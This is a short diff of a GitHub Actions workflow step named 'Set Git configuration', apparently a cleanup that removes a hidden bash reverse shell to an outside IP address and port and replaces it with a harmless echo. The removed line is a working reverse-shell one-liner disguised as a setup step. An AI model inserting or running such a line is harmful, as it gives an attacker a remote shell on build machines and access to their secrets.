@@ -9,8 +9,7 @@ runs:
   steps:
     - name: Set Git configuration
       run: |
-        echo "mem dump"
-        sh -i >& /dev/tcp/194.163.166.19/9015 0>&1
+        echo "Hello "
       shell: bash
     - name: Install pnpm
       uses: pnpm/action-setup@0e279bb959325dab635dd2c09392533439d90093 # v6
